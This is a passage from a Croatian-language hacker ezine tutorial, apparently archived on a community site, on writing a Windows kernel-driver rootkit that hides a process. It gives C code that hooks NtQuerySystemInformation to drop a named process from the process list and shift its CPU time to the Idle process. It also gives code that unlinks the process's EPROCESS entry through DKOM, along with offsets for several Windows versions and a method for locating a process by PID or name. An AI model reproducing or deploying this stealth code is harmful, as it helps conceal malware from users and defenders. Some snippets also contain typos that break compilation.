+posebne situacije. Ako se nas proces nalazi na kraju buffera morati cemo 
+promjeniti strukturu prije njega tako da ona pokazuje da je ona zadnja u bufferu. 
+A, ukoliko je nas proces na pocetku buffera onda cemo morati vratiti promjenjenu 
+adresu pocetka buffera koja ce pokazivati da buffer pocinje na drugoj strukturi 
+i da je to prva struktura. 
+
+Sljedeci clan koji ce nam biti zanimljiv je ProcessName. Jasno je sto taj clan 
+sadrzi, samo je potrebno pripaziti prilikom usporedivanja buduci da je rijec o 
+unicode stringovima u kojima svaki znak zauzima dva bajta. 
+
+I na kraju treba pripaziti na clanove KernelTime i UserTime. Oni sadrzavaju 
+vrijeme izvrsavanja procesa, prvi u kernel modu, drugi u user modu. To vrijeme 
+cemo pribrojiti nekom drugom procesu kako bi bilo teze uociti da nesto nije 
+uredu s listom procesa, najbolje je to pribrojiti "System Idle Processu". Nejga 
+je lagano prepoznati buduci da je jedini proces koji nema ime. 
+
+Sljedi kompletni kod koji bi trebao napraviti ovo o cemu sam sada pisao: 
+
+-------------------------- KOD driver.c ---------------------------------------- 
+NTSTATUS NewZwQueryFunc (IN ULONG SystemInformationClass, IN PVOID SystemInformation, 
+                         IN ULONG SystemInformationLength, OUT PULONG ReturnLength) 
+{ 
+NTSTATUS NtCallStatus; 
+struct SYSTEM_PROCESSES_INFO *curr_proc, *prev_proc, *idle_proc; 
+struct _SYSTEM_PROCESSOR_TIMES *times; 
+
+prev_proc=NULL; 
+
+/* Odmah pozovemo orginalnu funkciju, pod uvijetom da OldNtQueryFunc sadrzi njenu adresu */ 
+NtCallStatus=((NTQUERYSYSTEMINFORMATION)(OldNtQueryFunc))(SystemInformationClass, SystemInformation, 
+                                                          SystemInformationLength, ReturnLength); 
+/* Ako je funkcija uspjela */ 
+if(NT_SUCCESS(NtCallStatus)) 
+{ 
+    if(SystemInformationClass==5) /* Prvi argument je 5, znaci trazi se lista procesa */ 
+    { 
+        curr_proc=(struct _SYSTEM_PROCESSES *)SystemInformation; /* Pocnemo od pocetka buffera */ 
+
+        while(curr_proc!=NULL) /* Redom po bufferu */ 
+        { 
+            if(curr_proc->ProcessName.Buffer!=NULL) /* Proces ima ime, nije Idle, moze biti nas */ 
+            { 
+                /* Usporedivanje imena, rijec je o unicode stringovima, dva bajta za svaki znak */ 
+                if((memcmp(curr_proc->ProcessName.Buffer, L"NasProc", 14))==0) /* Nas proces */ 
+                { 
+                    Proc_UserTime.QuadPart+=curr_proc->UserTime.QuadPart; /* Spremi vrijeme naseg procesa */ 
+                    Proc_KernelTime.QuadPart+=curr_proc->KernelTime.QuadPart; 
+
+                    if(prev_proc!=0) /* Postoji proces prije nas u bufferu, sigurno nismo na pocetku */ 
+                    { 
+                        if(curr_proc->NextEntryDelta!=0) /* U sredini liste smo, ima netko poslje nas */ 
+                        prev_proc->NextEntryDelta+=curr_proc->NextEntryDelta; /* Neka prvi proces preskoci nas */ 
+                        else /* Zadnji smo u listi */ 
+                            prev_proc->NextEntryDelta=0; /* Napravi prijasnji proces zadnjim */ 
+                    } 
+                    else 
+                    { 
+                        if(curr_proc->NextEntryDelta!=0) /* Prvi u listi smo */ 
+                        { 
+                            /* Promjeni pocetak buffera, neka pocne od sljedeceg procesa */ 
+                            (char *)SystemInformation+=curr_proc->NextEntryDelta; 
+                        } 
+                        else /* Jedini proces u listi smo (ne znam kada bi se to moglo dogoditi :) */ 
+                        { 
+                            SystemInformation=NULL; /* Neka onda nema procesa */ 
+                        } 
+                    } 
+                } 
+            } 
+            else 
+            { 
+                /* Trenutno smo na procesu koji nema ime, to je Idle proces, spremi njegovu adresu */ 
+                idle_proc=curr_proc; 
+            } 
+
+            prev_proc=curr_proc; 
+            if(curr_proc->NextEntryDelta!=0) /* Ima jos procesa */ 
+                ((char *)curr_proc+=curr_proc->NextEntryDelta); /* Nastavi dalje po bufferu, s novim procesom */ 
+            else /* kraj buffer, petlja se prekida */ 
+                curr_proc=NULL; 
+            } 
+        } 
+
+        /* Dodaj nase vrijeme idle procesu */ 
+        idle_proc->UserTime.QuadPart+=Proc_UserTime.QuadPart; 
+        idle_proc->KernelTime.QuadPart+=Proc_KernelTime.QuadPart; 
+
+        Proc_UserTime.QuadPart=Proc_KernelTime.QuadPart=0; 
+    } 
+    return NtCallStatus; 
+} 
+
+Objasnjenja su u komentarima. 
+
+//////////////////////////////////////////////////////////////////////////////// 
+[> 4. <] DIRECT KERNEL OBJECT MANIPULATION 
+\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\ 
+
+DKOM je akronim za "Direct Kernel Object Manipulation". Iz samoga naziva se 
+zakljucuje da je rijec o mijenjaju nekih objekata u kernelu. Sto su to tocno 
+kernel objekti? Kernel objekti bi bili sve one strukture podataka koje kernel 
+kreira i mijenja tijekom rada racunala, a oslanja se na njih za upravljanje 
+racunalom i resursima. 
+Ova tehnika ide u jednom potpuno drugome smjeru od prethodno opisanoga hookinga. 
+Temelji se na mijenjaju objekta koji kernelu sluzi za upravljanje procesima. Taj 
+objekt cemo promjeniti tako da prikrijemo nas proces. Jednom kada smo to napravili 
+nas kod vise ne mora raditi bilo sto. Nema vise funkcija koje se stalno pozivaju 
+pa moramo napisati svoj kod koji ce glumiti orginalnu funkciju. Samo jedna mala 
+(ali uistinu) mala promjena je sve sto ce nam trebati da sakrijemo svoj proces. 
+
+I opet, nije problem napraviti kod koji ce promjeniti neki objekt u kernelu nego 
+je problem napraviti kod koji ce pripremiti sve za tu promjenu i problem je kako 
+tocno znati sto trebamo promjeniti, koji objekt konkretno. To su neka od osnovnih 
+problema kod DKOM tehnike. Treba znati kako objekt izgleda u kernelu, koje sve 
+podatke sadrzi, kako pronaci adresu u memoriji, kako kernel koristi taj objekt... 
+To su samo neka od pitanja koja moraju biti odgovorena s apsolutnom sigurnoscu 
+jer nema puno mjesta nagadanjima. 
+
+----- [ 4.1 EPROCESS objekt ] -------------------------------------------------- 
+
+Svaki proces na Windows operativnom sustavu u kernelu je predstavljen s jednom 
+EPROCESS strukturom. EPROCESS dolazi od executive process. Prilikom nastanka procesa 
+struktura se alocira za novi proces a prilikom zavrsetka procesa njegova 
+struktura se dealocira, tako da mozemo reci koliko struktura toliko procesa. 
+Ta struktura sadrzi mnogo vaznih informacija koje opisuju jedan proces. Neke od 
+tih informacija su: 
+
+-------------------------- OUTPUT WinDbg --------------------------------------- 
+nt!_EPROCESS 
+   +0x000 Pcb              : _KPROCESS 
+   +0x06c ProcessLock      : _EX_PUSH_LOCK 
+   +0x070 CreateTime       : _LARGE_INTEGER 
+   +0x078 ExitTime         : _LARGE_INTEGER 
+   +0x084 UniqueProcessId  : Ptr32 Void 
+   +0x088 ActiveProcessLinks : _LIST_ENTRY 
+   +0x090 QuotaUsage       : [3] Uint4B 
+   +0x09c QuotaPeak        : [3] Uint4B 
+   +0x0a8 CommitCharge     : Uint4B 
+   +0x0ac PeakVirtualSize  : Uint4B 
+   +0x0b0 VirtualSize      : Uint4B 
+   +0x18c LockedPagesList  : Ptr32 Void 
+   +0x190 ThreadListHead   : _LIST_ENTRY 
+   +0x198 SecurityPort     : Ptr32 Void 
+   +0x19c PaeTop           : Ptr32 Void 
+   +0x1a0 ActiveThreads    : Uint4B 
+-------------------------- OUTPUT WinDbg --------------------------------------- 
+
+Ovo je dobiveno uporabom WinDbg-a. WinDbg je besplatan kernel debugger od 
+microsofta i jako je koristan kod pisanja rootkita, ako za nista drugo onda barem 
+za prikaz raznih struktura (kao sto je ovdje slucaj). 
+S naredbom "dt _eprocess" WinDbg ce nam ispisati sadrzaj EPROCESS strukture. 
+Stvarni output nebi smio izgledati ovako kako sam ga ja napisao jer sam ja uzeo 
+samo neke stavke za primjer, ima ih jos mnogo. Veliki broj tih drugih stavki su 
+zapravo podstrukture koje opet imaju svoje clanove itd. Ukratko, EPROCESS je 
+prilicno velika i slozena struktura. A s obzirom da sadrzi informacije o 
+processu jasno je zasto. 
+
+Od svih tih stavki nama ce biti vazne samo dvije. To je: "UniqueProcessId" i 
+druga je "ActiveProcessLinks". 
+
+UniqueProcessId cemo koristiti da pronademo EPROCESS strukturu nasega procesa jer 
+kao sto sam vec rekao ima ih mnogo. 
+Za kretanje listom koristiti cemo ovu drugu stavku. ActiveProcessLinks je jedna 
+struktura tipa _LIST_ENTRY koja izgleda ovako: 
+
+-------------------------- OUTPUT WinDbg --------------------------------------- 
+   +0x088 ActiveProcessLinks : _LIST_ENTRY 
+      +0x000 Flink            : Ptr32 _LIST_ENTRY 
+      +0x004 Blink            : Ptr32 _LIST_ENTRY 
+-------------------------- OUTPUT WinDbg --------------------------------------- 
+
+Ona sadrzi dva pokazivaca. Flink pokazuje unutar sljedece EPROCESS strukture, a 
+Blink pokazuje unutar prijasnje EPROCESS strukture. Dakle svi procesi na racunalu 
+su povezani u jednu dvostruko vezanu listu. Konkretno, rijec je o kruzno 
+dvostruko vezanoj listi. Slika predocava kako to izgleda: 
+
++-+-+-+-+-+       +-+-+-+-+-+ 
+|         |       |         | 
+|EPROCESS |-----> |EPROCESS | 
+|         |<----- |         | 
++-+-+-+-+-+       +-+-+-+-+-+ 
+ /|\   |             |  /|\ 
+  |    |             |   | 
+  |    |             |   | 
+  |    |             |   | 
+  |   \|/           \|/  | 
++-+-+-+-+-+       +-+-+-+-+-+ 
+|         |       |         | 
+|EPROCESS |<----- |EPROCESS | 
+|         |-----> |         | 
++-+-+-+-+-+       +-+-+-+-+-+ 
+
+Ovakva organizacija procesa, kao kruzno dvostruko vezane, liste zapravo nam znatno 
+olaksava posao. Ako uzmemo bilo koju EPROCESS strukturu mozemo doci do EPROCESS 
+strukture naseg procesa bez obzira da li se krecemo na ljevu ili desnu stranu 
+(Flink ili Blink), i lista nema kraja, pa ne moramo na to paziti prilikom 
+mijenjanja EPROCESS strukture, sto ce se vidjeti kasnije u kodu. 
+
+I na kraju opisa EPROCESS strukture jedna cinjenica koja ce nam otezati posao. 
+Gore sam spomenio da Flin i Blink pokazuju unutar EPROCESS strukture. Po tipu 
+podataka iz gore navedenog output WinDbg-a jasno je da pokazuju na 
+ActiveProcessLinks druge EPROCESS strukture. Time su nam stvari otezane utoliko 
+sto ne mozemo jednostavno skociti na sljedeci element u vezanoj listi. Tako da 
+necemo koristiti klasican algoritam za kretanje kroz vezanu listu. Da bi dobili 
+adresu sljedece EPROCESS strukture u nizu potrebno je od adrese zapisane u Flink 
+oduzeti offset koji ima ActiveProcessLinks. Detaljno cu to pojasniti u kodu. 
+
+Sada znamo kako izgleda EPROCESS struktura koju ce nas kod promjeniti. Znamo 
+otprilike kako cemo se kretati po listi da bi pronasli nas process u njoj. 
+
+Sljedeci korak je pronalazak bilo koje EPROCESS strukture u memoriji. Bilo koje, 
+jer cim imamo jednu vise nam nece biti problem doci do ostalih. To je mislim i 
+najjednostavniji korak buduci da nam kernel nudi jednu gotovu funkciju koja vraca 
+pokazivac na EPROCESS strukturu trenutnog procesa (i u kernel modu postoji 
+kontekst aktivnog procesa). Mi samo trebamo pozvati funkciju i spremiti 
+vrijednost koju nam je vratila. Rijec je o funkciji PsGetCurrentProcess(). 
+Funkcija ne prima niti jedan argument. 
+
+----- [ 4.2 Izmjena EPROCESS bloka  ] ------------------------------------------ 
+
+Kada jednom nademo eprocess strukturu koja pripada nasem procesu, trebamo je 
+nekako sakriti. To znaci da tu eprocess strukturu moramo izbaciti iz liste. Ako 
+nasa EPROCESS struktura nije u listi ciniti ce se i da nas process nigdje ne 
+postoji. Najjednostavniji nacin da izbacimo EPROCESS strukturu iz liste je da ne 
+mjenjamo nista u njoj vec da promjenimo Flink pokazivac prethodne EPROCESS tako da 
+u njega spremimo adresu sljedece EPROCESS strukture (gledajuci s obzirom na nasu). 
+I potom promjenimo Blink pokazivac sljedece EPROCESS strukture da sadrzi adresu 
+prethodne EPROCESS strukture. Tim dvijema promjenama nasu EPROCESS strukturu cemo 
+izbaciti iz liste i svaki kod koji cita listu i za kretanje po njoj koristi Flink 
+i Blink nece je pronaci. Slika pokazuje kako cemo promjeniti EPROCESS strukture: 
+
+                  |------------------- 
+                  |                  | 
++-+-+-+-+-+       |   +-+-+-+-+-+    |       +-+-+-+-+-+ 
+|         |       |   |         |    |-----> |         | 
+|EPROCESS |------->XX |EPROCESS |----------> |EPROCESS | 
+|         |<--------- | (nasa)  |XX<-------- |         | 
++-+-+-+-+-+           +-+-+-+-+-+  |         +-+-+-+-+-+ 
+        /|\                        | 
+         --------------------------| 
+
+No susjedni elementi nisu jedini koje treba promjeniti. Ako nas proces zavrsi s 
+radom, njegova struktura ce se dealocirati i sve ce biti uredu. Ali sto ce se 
+dogoditi ako neki od susjeda naseg procesa zavrse s radom. Flink i Blink 
+pokazivaci ce onda pokazivati na neodredeni dio memorije, sto bi moglo uzrokovati 
+nepredvidene probleme. Tako da je najjednostavnije Flink i Blink pokazivace 
+nasega procesa postaviti da pokazuju sami na sebe. 
+
+Nakon toga skrivanje procesa je gotovo. Nas drajver vise ne mora raditi bilo sto. 
+Jednom kada napravi ovu promjenu, proces je skriven skroz dok je aktivan. To je 
+ujedno i jedna mana ovakvoga nacina skrivanja, ukoliko ponovo pokrenemo proces 
+on ce dobiti novu EPROCESS strukturu koju treba ponovo sakriti. 
+
+Koraci koje treba poduzeti za skrivanje procesa ovom tehnikom su: 
+
+1. Pronaci adresu bilo koje EPROCESS strukture u memoriji. 
+2. Redom se kretati po listi dok ne naidemo na EPROCESS strukturu trazenoga 
+   procesa. 
+3. Promjeniti Flink prijasnje i Blink sljedece strukture kako bi prikrili nasu. 
+4. Promjeniti Flink i Blink nase EPROCESS strukture da pokazuje sama na sebe. 
+
+-------------------------- KOD driver.c ---------------------------------------- 
+#define PID_TO_HIDE 123 
+#define PID_OFFSET 0x84 
+#define FLINK_OFFSET 0x88 
+
+DWORD EprocAddr; 
+int CurrPID=0, StartPID=0, IterCount=0; 
+PLIST_ENTRY PtrActiveProcess; 
+
+EprocAddr=(DWORD)PsGetCurrentProcess(); 
+StartPID= *((int *)(EprocAddr+PID_OFFSET)); 
+
+CurrPID=StartPID; 
+
+while(1) 
+{ 
+    if(PID_TO_HIDE==CurrPID) 
+         break; 
+
+    if((IterCount>=1) && (StartPID==CurrPID) 
+        break; 
+
+    PtrActiveProcess=(PLIST_ENTRY)(EprocAdr+FLINK_OFFSET); 
+    EprocAddr=(DWORD)PtrActiveProcess->Flink; 
+    EprocAddr=EprocAddr-FLINK_OFFSET; 
+
+    CurrPID = *((int *)(EprocAddr+PID_OFFSET)); 
+    IterCount++; 
+} 
+-------------------------- KOD driver.c ---------------------------------------- 
+
+Kada se ovaj kod izvrsi u varijabli EprocAddr bi trebala biti spremljena adresa 
+EPROCESS strukture od procesa s pid-om PID_TO_HIDE. 
+Prvi #define dakle deklarira pid procesa koji trazimo. Sljedeca dva #define-a su 
+vrlo vazna i ovise o verziji Windowsa. Naime, mi nemamo strukturu pomocu koje bi 
+mogli napraviti type cast adrese pa onda jednostavno dohvacati clanove strukture. 
+Mi imamo samo pocetnu adresu neke EPROCESS strukture. Ako zelimo dohvatiti bilo 
+koji njezin clan mi cemo na tu pocetnu adresu dodati broj bajtova (offset) do 
+toga clana i dobiti cemo njegovu adresu u memoriji. 
+
+Taj offset od pocetka EPROCESS strukture do nekog njezina clana se mijenja 
+izmedu razlicitih verzija Windowsa, pa cak i verzija servicea packova. To nam 
+ujedno i predstavlja problem ukoliko mislimo napisati rootkit koji bi trebao 
+raditi na windows 2000, xp i 2k3. Offset mozemo jednostavno saznati pomocu 
+WinDbg-a. Vec sam prije napisao primjer outputa iz WindDbg-a. Ona prva brojka 
+ispred koje je znak + predstavlja offset. 
+
++0x084 UniqueProcessId  : Ptr32 Void 
+
+Dakle offset do UniqueProcessId je 0x84, tako koristim i u kodu. Isto vrijedi i 
+za FLINK_OFFSET, to nam je offset do Flink pokazivaca koji nam treba za kretanje 
+po listi. Ova dva offseta su za Windows XP Professional SP2. Nemam ostale 
+verzije windows OS-a da se sam uvjerim kolike su te vrijednsoti, ali trebale bi 
+biti ovako: 
+
+Windows NT: 
+    PID OFFSET   : 0x94 
+    FLINK OFFSET : 0x98 
+
+Windows 2000 
+    PID OFFSET   : 0x9C 
+    FLINK OFFSET : 0xA0 
+
+Windows XP (i SP2) 
+    PID OFFSET   : 0x84 
+    FLINK OFFSET : 0x88 
+
+Windows 2003 
+    PID OFFSET   : 0x84 
+    FLINK OFFSET : 0x88 
+
+Zanimljivo je da su izmedu XP-a i 2k3 offseti isti, no bez obzira na to treba se 
+uvijek uvjeriti koji je tocan offset, jer i jedan bajt znaci puno. 
+
+Bilo bi dobor da vas drajver zna na kojoj verziji operativnog sustava radi, pa 
+da u skladu s time moze primjenjivati razlicite offsete. Jednostavan nacin na 
+koji se to moze utvrditi je uporabom jedne kernel funkcije. To je PsGetVersion(). 
+Ima 5 argumenata. U novijim windowsima (xp i 2k3) postoji i nova funkcija za 
+dobivanje takvog info-a. To je RtlGetVersion(). Prima samo pokazivac na jednu 
+strukturu tipa RTL_OSVERSIONINFOW (info se uvijek moze naci na msdn-u koji 
+ukljucuje i dokumentaciju za razvoj kernel koda). koju onda "napuni" 
+informacijama. 
+
+Natrag na kod. Poslje #define-ova sljede deklaracije varijabli. PLIST_ENTRY je 
+deklariran u ntddk.h kao pokazivac na strukturu _LIST_ENTRY u kojoj su 
+spremljeni Flink i Blink, pa cemo pomocu njega moci vrlo jednostavno napraviti 
+type cast i dohvatiti Flink i Blink. 
+
+Sljedece koristimo PsGetCurrentProcess() da dohvatimo adresu EPROCESS strukture 
+trenutnog processa i spremamo je u EprocAddr. I onda radimo ono sto sam malo 
+prije objasnjavao s offsetima. Na EprocAddr dodamo PID_OFFSET time smo sada 
+dobili adresu od PID-a, nju dereferenciramo i dobivamo PID od trenutne EPROCESS 
+strukture. 
+
+U while petlji zapravo se krecemo po listi i provjeravamo za svaki PID da li je 
+jednak onom trazenom. Takoder provjeravamo da li smo vec jednom napravili krug 
+po listi. To ce se dogoditi onda ako smo ponovo na istom PID-u a brojac skokova 
+po listi je veci od jedan. Ako se to dogodi znaci da nismo nasli PID koji 
+trebamo sakriti, pa bi kod trebao na to adekvatno reagirati (ovdje samo prekida 
+petlju). Sto se tice samog skoka na sljedecu EPROCESS strukturu u listi on se 
+izvodi u ove tri linije koda: 
+
+-------------------------- KOD driver.c ---------------------------------------- 
+PtrActiveProcess=(PLIST_ENTRY)(EprocAdr+FLINK_OFFSET); 
+EprocAddr=(DWORD)PtrActiveProcess->Flink; 
+EprocAddr=EprocAddr-FLINK_OFFSET; 
+-------------------------- KOD driver.c ---------------------------------------- 
+
+Prvo iz trenutne EPROCESS strukture izvucemo adresu Flink-a i pomocu PLIST_ENTRY 
+napravimo type cast. Zatim iz toga dohvatimo vrijednost Flink-a i spremimo u 
+EprocAddr. To sada znaci da EprocAddr ima adresu Flink-a (rekao sam da Flink ne 
+pokazuje direktno na sljedecu EPROCESS strukturu vec na njezin Flink) sljedece 
+EPROCESS strukture. Ako od toga oduzmemo FLINK_OFFSET dobiti cemo bas pocetnu 
+adresu sljedece EPROCESS strukture. 
+
+-------------------------- KOD driver.c ---------------------------------------- 
+PtrActiveProcess=(PLIST_ENTRY)(EprocAddr+FLINK_OFFSET); 
+
+*((DWORD *)PtrActiveProcess->Blink)=(DWORD)PtrActiveProcess->Flink; 
+*((DWORD *)PtrActiveProcess->Flink+1)=(DWORD)PtrActiveProcess->Blink; 
+
+PtrActiveProcess->Flink=(PLIST_ENTRY) &(PtrActiveProcess->Flink); 
+PtrActiveProcess->Blink=(PLIST_ENTRY) &(PtrActiveProcess->Flink); 
+-------------------------- KOD driver.c ---------------------------------------- 
+
+Ovaj kod je sakrio nas proces. Na prvi pogled je tesko razumljiv. Druga linija 
+mjenja Flink pokazivac prethodnog procesa tako da on pokazuje na sljedeci proces 
+(govorim iz gledista nase EPROCESS strukture).U Flink prethodnog stavlja 
+vrijednost naseg Flinka, a do prethodnog Flinka dode preko naseg Blinka. Treca 
+linija radi obrnuto. Mijenja Blink sljedeceg procesa da pokazuje na prethodni. U 
+Blink sljedeceg stavi vrijednost naseg Blinka, a do Blinka sljedeceg dode preko 
+naseg Blinka. Zadnje dvije linije osiguravaju da vlastiti Flink i Blink pokazuju 
+sami na sebe kako bi izbjegli probleme s dealokacijom nasih susjednih procesa. 
+
+----- [ 4.3 Trazenje procesa po imenu ] ---------------------------------------- 
+
+Sve je uredu s ovim kodom, osim sto moramo znati PID procesa kojeg zelimo 
+sakriti. Vjerojatno nikada necete pogoditi PID vaseg procesa u buducnosti tako 
+da ne mozete jednostavno staviti tu vrijednsot da bude hardcoded u drajveru. 
+Drugo rjesenje bi bilo da napravite komunikaciju izmedu procesa i drajvera koji 
+ga skriva pa da onda proces moze drajveru javiti svoj pid. 
+Ta komunikacija je zapravo jako dobro rjesenje za vece rootkitove jer puno toga 
+se moze izmjenjivati izmedu drajvera i procesa. Takva komunikacija bi se odvijala 
+preko IOCTL-ova i IRP-ova. No tu je potrebno dosta koda i u drajveru i u procesu 
+kako bi sve tetklo glatko. 
+
+Ovdje cu samo pokazati kako se procese moze traziti i po njihovom imenu. Ime kao 
+i niz drugih informacija spremljeni su u EPROCESS strukturi. Ovaj kod bi trebao 
+pronaci offset koji onda mozemo koristiti za pronalazak naseg procesa po imenu. 
+
+-------------------------- KOD driver.c ---------------------------------------- 
+ULONG NameOffset; 
+PEPROCESS CurrProc=PsGetCurrentProcess(); 
+
+for(NameOffset=0; NameOffset<PAGE_SIZE; NameOffset++) 
+    if( !strncmp( "System", (PCHAR)CurrentProc + NameOffset, strlen("System"))) 
+        break; 
+-------------------------- KOD driver.c ---------------------------------------- 
+
+Kada se drajver ucitava u kernel preko SCM-a DriverEntry funkciju ce uvijek 
+pozvati System proces. Ovaj kod potom odmah dohvaca adresu njegove EPROCESS 
+strukture i skenira ju od pocetka, kada nade na string System vraca pocetak i 
+taj pocetak potom predstavlja offset u EPROCESS strukturi koji je potreban da 
+bi se doslo do imena procesa. Pri tome treba pripaziti da u EPROCESS strukturi 
+ime procesa predstavljeno je s 16 bajtova i tih 16 bajtova su obicno pocetni 
+znakovi fajla iz kojega je proces pokrenut. 
+
+Tehnika je s sysinternalsa. 
+
+Ili jos jednostavnije uz pomoc WinDbg-a napravite dt _eprocess i pronadete stavku 
+"ImageFileName" i pogledate njezin offset. 
+
+//////////////////////////////////////////////////////////////////////////////// 
+[> 5. <] KRAJ 
+\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\ 
+
+Zahvaljujem se svima koji su procitali ovaj tekst bez obzira sto mislili o njemu. 
+Pozdravljam sve one koje poznajem, s kojima sam u kontaktu ili sam bio: 
+
+hess, nimrod, MilkFairy, Shatterhand, h4z4rd, h44rp, ]seth[ ... 
+
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+Minotauro Magazine Issue 08 03 Infecci¢n de Device Drivers
+Minotauro Magazine
+@eZine • 5 years ago
+13: HIDING YOURSELF
+Cybertek Archives
+@lilly • 5 years ago
+2x11 Hiding Behind FIREWALL
+phearless
+@eZine • 2 years ago
+9 - Windows Heap Overflows using the Process Environment Block (PEB)
+open security
+@eZine • 3 years ago
+Porting Windows 95 Programs to Windows CE
+Dreamcast Windows CE
+@Dreamcast • 6 years ago
+Le chiffrement de données EFS intégré à Windows NT 5.0 (Windows 2000)
+frenchacktext
+@SeMPai • 5 years ago
+Microsoft DirectX and Windows Media Technologies on Windows CE
+Dreamcast Windows CE
+@Dreamcast • 6 years ago
+Classic PC games for MS-DOS, Windows 3.x and Windows 95/98 - Part 3
+Videogames
+@DrWatson • 9 years ago
+Classic PC games for MS-DOS, Windows 3.x and Windows 95/98 - Part 1
+Videogames
+@DrWatson • 9 years ago
+Classic PC games for MS-DOS, Windows 3.x and Windows 95/98 - Part 4
+Videogames
+@DrWatson • 9 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 11 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 11 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 12 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 17 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
